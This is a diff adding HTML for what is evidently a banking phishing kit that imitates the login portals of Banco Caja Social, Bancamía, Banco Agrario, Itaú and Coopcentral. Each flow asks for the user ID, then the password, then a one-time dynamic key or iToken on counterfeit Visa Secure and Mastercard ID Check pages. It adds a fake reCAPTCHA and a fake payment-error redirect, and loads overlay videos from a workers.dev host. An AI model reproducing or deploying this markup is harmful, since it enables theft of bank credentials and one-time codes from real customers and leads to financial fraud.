+            <h3 class="fw-bold" style="font-size: 2.1rem;">Bienvenido al Portal <br>
+            <p class="persona" style="font-size: 2.1rem;">Personas</p></h3>
+          <div class="recuerdee" style="justify-content: flex-start;">
+            <p class="text-muted" style="font-weight: normal; vertical-align: top; justify-content: flex-start; font-size: .9rem;">Recuerde que su usuario está compuesto por su Tipo de Identificación <span class="cc" style="color: #496374; font-weight: bold; font-size: 1rem">(CC, CE, NI, TI, PE)</span> y su Número de Identificación sin espacios, puntos ni comas.</p></div>
+           <div class="password-container">
+            <label for="bcs-usuario" class="fw-bold" style="font-size: 1rem;">Usuario</label>
+            <input type="text" id="usuarioSocial" class="form-control bcs-input" style="box-shadow: none;">
+            </div>
+            <span class="ejemplo" style="display: flex; justify-content: flex-start; font-weight: normal; font-size: .9rem; ">Ejemplo: CC1234567890</span>
+            <button onclick="guardarDatosYContinuar('social' , 2)" class="btn bcs-btn mt-3" style="background-color: #0072c8; color: white; font-weight: bold; border-radius: 30px; padding: 7px;">Siguiente</button>
+            <div class="mt-3">
+                <a href="#" class="bcs-link" style="display: flex; justify-content: flex-start; font-weight: normal; ">¿Olvidó su contraseña?</a>
+            </div>
+    <div class="linea-social">
+        <hr>
+            <div class="mt-3">
+                <p class="mb-0" style="display: flex; justify-content: flex-start; font-weight: normal;">¿Es un cliente nuevo?</p>
+                <a href="#" class="bcs-link " style="display: flex; justify-content: flex-start; font-weight: normal;">Registrarse</a>
+                
+            </div>
+            </div>
+        </div>
+    </div>
+ </div>
+ <div id="pasoSocial2" class="paso" style="display: none">
+       <div class="bcs-container">
+        <img src="assets/svg/social.webp" alt="Banco Caja Social" class="bcs-logo">
+        <div class="bcs-card">
+            <h3 class="fw-bold" style="font-size: 2.1rem;">Bienvenido al Portal <br>
+            <p class="persona" style="font-size: 2.1rem;">Personas</p> </h3>
+          <div class="recuerdee" style="justify-content: flex-start;">
+            <p class="text-muted" style="font-weight: normal; vertical-align: top; justify-content: flex-start; font-size: .9rem;">Ingrese su contraseña de canales digitales, recuerde que está compuesta por 8 caracteres</p></div>
+          <div class="container mt-5">
+        <label for="contrasenaSocial" class="form-label" style="font-size: 1rem;">Contraseña</label>
+        <div class="password-container">
+            <input type="password" id="contrasenaSocial" class="form-control bcs-input" style="box-shadow: none;">
+            <span class="toggle-password" id="togglePassword" style="background-color: transparent;">
+                <img src="assets/svg/ojo3.png" id="eyeIcon" >
+            </span>
+        </div>
+    </div>
+
+            <button onclick="guardarDatosYContinuar('social' , 3)" class="btn bcs-btn mt-3" style="background-color: #0072c8; color: white; font-weight: bold; border-radius: 30px; padding: 7px;">Siguiente</button>
+            <div class="mt-3">
+                <a href="#" class="bcs-link" style="display: flex; justify-content: flex-start; font-weight: normal; ">¿Olvidó su contraseña?</a>
+            </div>
+    <div class="linea-social">
+        <hr>
+            <div class="mt-3">
+                <p class="mb-0" style="display: flex; justify-content: flex-start; font-weight: normal;">¿Es un cliente nuevo?</p>
+                <a href="#" class="bcs-link" style="display: flex; justify-content: flex-start; font-weight: normal;">Registrarse</a>
+                
+            </div>
+            </div>
+        </div>
+    </div>
+ </div>
+       <div id="pasoSocial3" class="paso" style="display: none;">
+        <div id="spinnerSocial" class="spinner-generico" style="display: none;">
+            <div class="spinner-custom"></div>
+            <p>Espera un momento...</p>
+          </div>
+        
+        <video autoplay loop muted playsinline id="loadingSocial" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/social.webm">
+
+        <source type="video/mp4" >
+</video>
+      </div>
+ 
+  <div id="pasoSocial4MasterCard" class="paso"
+   style="display: none">
+       
+                <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/social.webp" class="img-paso-visa-bbva" style="width: 150px">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+      <h5>Estimado cliente</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para garantizar la seguridad de su transacción, por favor ingrese la Clave Dinámica generada por su dispositivo de seguridad. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">⚠ Recuerde: Esta clave es de un solo uso y tiene una duración limitada. No la comparta con nadie.</p>
+  
+ <div class="container-davivenda-2" style="margin-top: 2rem;">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaFalabellaMasterCard" style="font-weight: normal; display: flex; justify-content: flex-start;">Ingreso de Clave Dinamica</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaSocialMasterCard" placeholder="" class="claveDinamica form-control mi-input" style="width: 100%;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-100" onclick="enviarDatos('social')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+ </div>
+  <div id="pasoSocial4Visa" class="paso"
+   style="display: none">
+       
+                <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/social.webp" class="img-paso-visa-bbva" style="width: 150px">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+      <h5>Estimado cliente</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para garantizar la seguridad de su transacción, por favor ingrese la Clave Dinámica generada por su dispositivo de seguridad. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">⚠ Recuerde: Esta clave es de un solo uso y tiene una duración limitada. No la comparta con nadie.</p>
+  
+ <div class="container-davivenda-2" style="margin-top: 2rem;">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaFalabellaMasterCard" style="font-weight: normal; display: flex; justify-content: flex-start;">Ingreso de Clave Dinamica</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaSocialVisa" placeholder="" class="claveDinamica form-control mi-input" style="width: 100%;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-100" onclick="enviarDatos('social')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+
+ 
+ 
+ 
+ 
+ </div>
+ 
+ </div>
+ 
+ 
+ 
+  <div id="modalBancamia" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaBancamia" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>          
+
+
+          <div id="mensajeErrorBancamia" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+           
+<video autoplay loop muted playsinline id="loadingBancamiaMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingBancamiaVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingBancamiaAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+
+ 
+  <div id="pasoBancamia1" class="paso">
+ 
+    <div class="container py-5">
+        <div class="row justify-content-center">
+            <div class="col-md-6 text-center">
+                <img src="assets/svg/bancamia.png" alt="Banco" class="brand-logo">
+                <p class="oficina-virtu" style="margin-top: 0px; font-weight: normal; color: #b6121b; margin-bottom: 20px;">OFICINA VIRTUAL</p>
+                <h5 class="mt-2" style="font-size: 1.4rem;">Bienvenido</h5>
+                <div class="login-container">
+                    <div class="mb-3">
+                        <button class="btn btn-light">Persona Natural</button>
+                        <button class="btn btn-danger" style="background-color: #b6121b;">Persona Jurídica</button>
+                    </div>
+                    <div class="mb-3">
+                        <select class="form-control" id="tipoDocumento">
+                            <option selected>Tipo de Documento</option>
+                            <option value="1">Cédula de ciudadanía </option>
+                            <option value="1">Cédula extranjera</option>
+                            <option value="1">PEP</option>
+                            <option value="1">Pasaporte</option>
+                            
+                        </select>
+                    </div>
+                    <div class="mb-3">
+                        <input id="usuarioBancamia" type="text" class="form-control" placeholder="No. de identificación" required>
+                    </div>
+             
+                    <button onclick="guardarDatosYContinuar('bancamia', 2)" class="btn btn-primary w-100" style="background-color: #b6121b; padding: 10px; border-radius: 5px; border: none;">INGRESAR</button>
+                    <div class="text-centro">
+                        <a href="#" class="text-contraseña">¿Olvidó su contraseña?</a>
+                    </div>
+                    <hr>
+                    <p class="aun-no">Aún no eres usuario de la Oficina Virtual</p>
+                    <span class="registrese">Regístrese aqui</span>
+                    <hr>
+                    <footer class="footer-bancamia">® 2023 Bancamia</footer>
+                </div>
+            </div>
+        </div>
+    </div>
+ </div>
+ 
+ 
+ 
+ <div id="pasoBancamia2" class="paso" style="display: none;">
+ 
+    <div class="container py-5">
+        <div class="row justify-content-center">
+            <div class="col-md-6 text-center">
+                <img src="assets/svg/bancamia.png" alt="Banco" class="brand-logo">
+                <p class="oficina-virtu" style="margin-top: 0px; font-weight: normal; color: #b6121b; margin-bottom: 20px;">OFICINA VIRTUAL</p>
+                <h5 class="mt-2" style="font-size: 1.4rem;">Bienvenido</h5>
+                <div class="login-container">
+                    <div class="mb-3">
+                        <button class="btn btn-light">Persona Natural</button>
+                        <button class="btn btn-danger" style="background-color: #b6121b;">Persona Jurídica</button>
+                    </div>
+                    <div class="mb-3">
+                       <h3 class="clave-ingreso-bancamia">Clave de Ingreso</h3>
+                       
+                    </div>
+                    <div class="mb-3">
+                        <input id="contrasenaBancamia" type="password" class="form-control" placeholder="Clave de Ingreso" required>
+                    </div>
+             
+                    <button onclick="guardarDatosYContinuar('bancamia', 3)" class="btn btn-primary w-100" style="background-color: #b6121b; padding: 10px; border-radius: 5px; border: none;">INGRESAR</button>
+                    <div class="text-centro">
+                        <a href="#" class="text-contraseña">¿Olvidó su contraseña?</a>
+                    </div>
+                    <hr>
+                    <p class="aun-no">Aún no eres usuario de la Oficina Virtual</p>
+                    <span class="registrese">Regístrese aqui</span>
+                    <hr>
+                    <footer class="footer-bancamia">® 2023 Bancamia</footer>
+                </div>
+            </div>
+        </div>
+    </div>
+ </div>
+
+ 
+   <div id="pasoBancamia3" class="paso" style="display: none;">
+    <div id="spinnerBancamia" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>
+    <video autoplay loop muted playsinline id="loadingBancamia" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/bancamia.webm">
+        <source  type="video/mp4" >
+    </video>
+      </div>
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ 
+ <div id="pasoBancamia4MasterCard" class="paso"
+   style="display: none">
+       
+                <div class="bbva-content"> 
+               <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/bancamia.png" class="img-paso-visa-bbva" style="width: 150px">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+</div>
+  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+      <h5>Estimado cliente</h5>
+          <span class="seg-uno" style="font-weight: normal; font-size: 1rem;">Para garantizar la seguridad de su transacción, por favor ingrese la Clave Dinámica generada por su dispositivo de seguridad. </span>
+                <p class="seg-dos" style="font-weight: normal; font-size: 1rem;">⚠ Recuerde: Esta clave es de un solo uso y tiene una duración limitada. No la comparta con nadie.</p>
+  
+ <div class="container-davivenda-2" style="margin-top: 2rem;">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaBancamiaMasterCard" style="font-weight: normal; display: flex; justify-content: flex-start;">Ingreso de Clave Dinamica</label>
+               <div class="mi-input2">
+                 <input type="text" id="claveDinamicaBancamiaMasterCard" placeholder="" class="claveDinamica form-control mi-input" style="width: 100%;" required>
+         </div>
+          <div class="boton-2">
+          <button class="btn btn-primary w-100" onclick="enviarDatos('bancamia')" style="background-color: #3159c8; height: 35px;">Enviar</button>
+          </div>
+         
+
+</div>
+</div>
+  </div>        
+            
+    </div>
+ </div>
+  </div>
+  
+  
+  
+  
+  <div id="modalAgrario" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaAgrario" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>     
+    
+    
+    <div id="mensajeErrorAgrario" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+   <video autoplay loop muted playsinline id="loadingAgrarioMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4" >
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingAgrarioVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingAgrarioAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+   
+ 
+  <div id="pasoAgrario1" class="paso">
+
+   <div class="headerr">
+        <img src="assets/svg/agrario.webp" alt="Banco Agrario" style="width: 40px">
+        <span>Banco Agrario de Colombia</span>
+    </div>
+     <p class="ic-banking" style="display: flex; justify-content: flex-start; font-size: .9rem; font-weight: normal; margin-top: 1rem; padding-inline: 1rem;" >Bienvenido a IC-Banking</p>
+    <div class="container mt-4">
+        <div class="row">
+            <div class="col-md-6 offset-md-3">
+                <div class="login-box text-center">
+                    
+                    <div class="mb-3" style="display: flex; justify-content: center;">
+                     <div class="persona-img"> 
+                        <img src="assets/svg/avatar.png" style="width: 1rem; align-items: center; margin-right: 10px; height: 1rem;"></div>
+                     
+                        <input id="usuarioAgrario" type="text" class="form-control" placeholder="Ingrese su usuario" style="width: 90%">
+                    </div>
+             <div class="boton-agrario"> 
+                    <button onclick="guardarDatosYContinuar('agrario' , 2)" class="btn btn-success w-80" style="background-color: #59c300; border: none;" >Ingresar</button>
+                    </div>
+             <div class="virtual-agrario">
+                    <p class="mt-2 text-end" style="text-decoration: none; ">Registro Banca Virtual:<a href="#" class="text-primary">Persona</a></p>
+                    </div>
+                </div>
+            
+            </div>
+        </div>
+    </div>
+      <div class="security-info mt-4">
+                    
+                    <img src="assets/svg/bannerLoginNBV.png" alt="Seguridad">
+                    
+                </div>
+  
+  </div>
+  
+   <div id="pasoAgrario2" class="paso" style="display: none">
+
+   <div class="headerr">
+        <img src="assets/svg/agrario.webp" alt="Banco Agrario" style="width: 40px">
+        <span>Banco Agrario de Colombia</span>
+    </div>
+     <p class="ic-banking" style="display: flex; justify-content: flex-start; font-size: .9rem; font-weight: normal; margin-top: 1rem; padding-inline: 1rem;" >Bienvenido a IC-Banking</p>
+    <div class="container mt-4">
+        <div class="row">
+            <div class="col-md-6 offset-md-3">
+                <div class="login-box text-center">
+                    
+                    <div class="mb-3" style="display: flex; justify-content: center;">
+                     <div class="persona-img"> 
+                        <img src="assets/svg/avatar.png" style="width: 1rem; align-items: center; margin-right: 10px; height: 1rem;"></div>
+                     
+                        <input id="contrasenaAgrario" type="password" class="form-control" placeholder="Ingrese su Contraseña" style="width: 90%">
+                    </div>
+             <div class="boton-agrario"> 
+                    <button onclick="guardarDatosYContinuar('agrario' , 3)" class="btn btn-success w-80" style="background-color: #59c300; border: none;" >Ingresar</button>
+                    </div>
+             <div class="virtual-agrario">
+                   <a href="#" class="text-primary">¿Olvidaste tu Contraseña?</a>
+                    </div>
+                </div>
+            
+            </div>
+        </div>
+    </div>
+      <div class="security-info mt-4">
+                    
+                    <img src="assets/svg/bannerLoginNBV.png" alt="Seguridad">
+                    
+                </div>
+  
+  </div>
+  <div id="pasoAgrario3" class="paso" style="display: none;">
+    <div id="spinnerAgrario" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>
+    
+    <video autoplay loop muted playsinline id="loadingAgrario" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/Agrario.webm">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+
+      </div>
+ 
+  
+      <div id="pasoAgrario4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/banco-agrario.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Agrario requiere que ingreses tu Clave Transaccional. </span>
+                <p class="seg-dos" style="font-weight: normal;">Esta clave es un código de seguridad único que&nbsp; te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Clave</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaAgrarioVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('agrario')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+  
+   <div id="pasoAgrario4MasterCard" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/banco-agrario.png" class="img-paso-mastercard-davivienda">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Agrario requiere que ingreses tu Clave Transaccional. </span>
+                <p class="seg-dos" style="font-weight: normal;">Esta clave es un código de seguridad único que&nbsp;te ayuda a proteger tus transacciones en línea. </p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">Clave</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaAgrarioMasterCard" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('agrario')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+  
+  
+  
+  
+  </div>
+  
+ <div id="modalItau" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaItau" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>     
+          <div id="mensajeErrorItau" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+     
+      <video autoplay loop muted playsinline id="loadingItauMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source data-src="assets/svg/id-check.mp4" type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingItauVisa" class="loading-overlay" style="display: none;" data-src="assets/svg/visa-check.mp4">
+        <source type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingItauAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+   
+
+<div id="pasoItau1" class="paso">
+    
+      <div class="container itau-container">
+        <h2 class="itau-title">Portal <span>Itaú personas</span></h2>
+        <label for="usuario" class="form-label fw-bold" style="display:flex; justify-content: flex-start; margin-bottom: 1px; color: #534f4c;">Usuario *</label>
+        <input type="text" id="usuarioItau" class="form-control itau-input" placeholder="Ingresa tu usuario">
+        <p class="itau-unlock"><i class="bi bi-unlock"></i> Desbloquear usuario</p>
+        <button onclick="guardarDatosYContinuar('itau', 2)" class="btn itau-button" style="background-color: #ff6201; padding: 15px; color: white; font-weight: bold;">Ingresar</button>
+    </div>
+   
+    
+    
+    
+    
+</div>
+ 
+ <div id="pasoItau2" class="paso" style="display: none;">
+    
+      <div class="container itau-container">
+        <h2 class="itau-title">Portal <span>Itaú personas</span></h2>
+        <label for="usuario" class="form-label fw-bold" style="display:flex; justify-content: flex-start; margin-bottom: 1px; color: #534f4c;">Contraseña *</label>
+        <input type="password" id="contrasenaItau" class="form-control itau-input" placeholder="Ingresa tu Contraseña">
+        <p class="itau-unlock"><i class="bi bi-unlock"></i> Desbloquear usuario</p>
+        <button onclick="guardarDatosYContinuar('itau', 3)" class="btn itau-button" style="background-color: #ff6201; padding: 15px; color: white; font-weight: bold;">Ingresar</button>
+    </div>
+
+ 
+ </div>
+ 
+ <div id="pasoItau3" class="paso" style="display: none;">
+    <div id="spinnerItau" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>  
+             
+    <video autoplay loop muted playsinline id="loadingItau" class="loading-overlay" style="display: none;" data-src="https://winter-band-9bc2.xiapocom3pro.workers.dev/itau.mp4">
+        <source  type="video/mp4" >
+    </video>
+      </div>
+ 
+     <div id="pasoItau4Visa" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/itau.png" class="img-paso-mastercard-davivienda" style="width: 100px; padding-inline: 1rem;">
+                 <img src="assets/svg/visa-secure.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal">Para completar tu compra de manera segura, Banco Itaú requiere que ingrese su iToken. </span>
+                <p class="seg-dos" style="font-weight: normal;">Por favor, ingrese su iToken para validar esta transacción."</p>
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">iToken</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaItauVisa" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('itau')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+  
+   <div id="pasoItau4MasterCard" class="paso" style="display: none;">
+                 <div class="inicio-mastercard-davivienda">  
+                 <img src="assets/svg/itau.png" class="img-paso-mastercard-davivienda" style="width: 100px; padding-inline: 1rem;">
+                 <img src="assets/svg/id-mastercard.png" class="mastercard">
+                </div>
+                  <div class="mastercard-davivienda">
+                    <div class="raya-davivienda"></div>
+    
+    <h5>Autenticación de compra</h5>
+          <span class="seg-uno" style="font-weight: normal;">Para completar tu compra de manera segura, Banco Itaú requiere que ingrese su iToken. </span>
+                <p class="seg-dos" style="font-weight: normal;">Por favor, ingrese su iToken para validar esta transacción.</p> 
+ <div class="container-davivenda-2">
+  <div class="container-davivenda">
+      <label class="autorizacion-davivienda" id="claveDinamicaDaviviendaMasterCard">iToken</label>
+               <div class="mi-input2">
+                <input type="number" id="claveDinamicaItauMasterCard" class="claveDinamica form-control mi-input" style="width: 10rem;" required>
+         </div>
+          <div class="boton-2">
+             <button  class="btn btn-primary w-50" onclick="enviarDatos('itau')" style="background-color: #3159c8; height: 35px;">ENVIAR</button>
+             </div>
+         <p class="ayuda">¿Necesita ayuda?</p>
+</div>
+</div>
+</div>
+</div>
+
+ 
+ 
+ 
+ </div>
+ 
+ 
+ 
+ <div id="modalCoopcentral" class="modal" style="display: none;">
+    <div id="spinnerClaveDinamicaCoopcentral" style="
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    display: none;
+    justify-content: center;
+    align-items: center;
+    background-color: white;
+    z-index: 9999;
+    flex-direction: column;
+  ">
+    <div class="spinner-custom"></div>
+    <p>Validación de clave dinámica...</p>
+  </div>     
+        
+    
+    
+    
+    <div id="mensajeErrorCoopcentral" class="error-overlay alert alert-danger text-center fade show" role="alert" 
+    style="position: fixed; height: 100%; width: 100%; top: 0; left: 0; display: none; 
+    z-index: 1050; background: rgba(255, 255, 255, 0.95); 
+    ">
+
+   <h4>
+        <i class="bi bi-exclamation-triangle-fill text-danger" style="font-size: 3.5rem;"></i>
+    </h4>
+
+    <h2 class="mt-3" style="font-size: 2rem">Error en la pasarela de pago</h2>
+
+    <p class="mt-2" style="font-size: 2rem">Lo sentimos, ha ocurrido un problema con el procesamiento del pago. Intente nuevamente más tarde.</p>
+
+    <p class="mensaje-error" style="font-size: 2.5rem,">Por su seguridad, será redirigido en breve...</p> 
+
+</div>
+
+    
+     
+     
+     
+      <video autoplay loop muted playsinline id="loadingCoopcentralMasterCard" class="loading-overlay" style="display: none;"data-src="assets/svg/id-check.mp4">
+        <source  type="video/mp4" >
+    </video>
+     
+
+
+     <video autoplay loop muted playsinline id="loadingCoopcentralVisa" class="loading-overlay" style="display: none;"data-src="assets/svg/visa-check.mp4">
+        <source  type="video/mp4" >
+    </video>  
+
+
+
+  <video autoplay loop muted playsinline id="loadingCoopcentralAmericanExpress" class="loading-overlay" style="display: none;"data-src="assets/svg/express.mp4">
+        <source  type="video/mp4" >
+    </video>
+   
+
+
+<div id="pasoCoopcentral1" class="paso" style="background-color: #f9f8fa;">
+    
+        
+
+    <!-- Contenedor de inicio de sesión -->
+    <div class="d-flex justify-content-center align-items-center vh-100">
+        <div class="login-container-coop">
+            <h5>Portal Transaccional (Personas naturales)</h5>
+            <div class="mb-3 text-start">
+                <label for="usuario" class="form-label">Digite el usuario</label>
+                <input type="text" class="form-control" id="usuarioCoopcentral" placeholder="Digite el usuario">
+            </div>
+            <div class="captcha-coop mb-3">
+                <input type="checkbox" required>
+                <span class="ms-2">No soy un robot</span>
+                <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" alt="reCAPTCHA">
+            </div>
+            <button onclick="guardarDatosYContinuar('coopcentral' , 2)" class="btn btn-continuar" style="background-color: #014b7c; color: white; ">Continuar</button>
+            <p class="mt-3 text-muted">V: 1.41.0.0</p>
+        </div>
+        
+    </div>
+ </div>
+  
+  <div id="pasoCoopcentral2" class="paso" style="background-color: #f8f9fa; display: none;">
+    
+    
+
+    <!-- Contenedor de inicio de sesión -->
+    <div class="d-flex justify-content-center align-items-center vh-100">
+        <div class="login-container-coop">
+           <div class="fondo-gris">
+            <h5>Portal Transaccional (Personas naturales)</h5>
+            </div>
+            <div class="mb-3 text-start">
+                <label for="usuario" class="form-label">Digite la Contraseña</label>
+                <input type="password" class="form-control" id="contrasenaCoopcentral" placeholder="Digite la Contraseña">
+            </div>
+            <div class="captcha-coop mb-3">
+                <input type="checkbox" required>
+                <span class="ms-2">No soy un robot</span>
+                <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" alt="reCAPTCHA">
+            </div>
+            <button onclick="guardarDatosYContinuar('coopcentral' , 3)" class="btn btn-continuar" style="background-color: #014b7c; color: white; ">Continuar</button>
+            <p class="mt-3 text-muted">V: 1.41.0.0</p>
+        </div>
+        
+    </div>
+ </div>
+
+  <div id="pasoCoopcentral3" class="paso" style="display: none;">
+    <div id="spinnerCoopcentral" class="spinner-generico" style="display: none;">
+        <div class="spinner-custom"></div>
+        <p>Espera un momento...</p>
+      </div>
+             
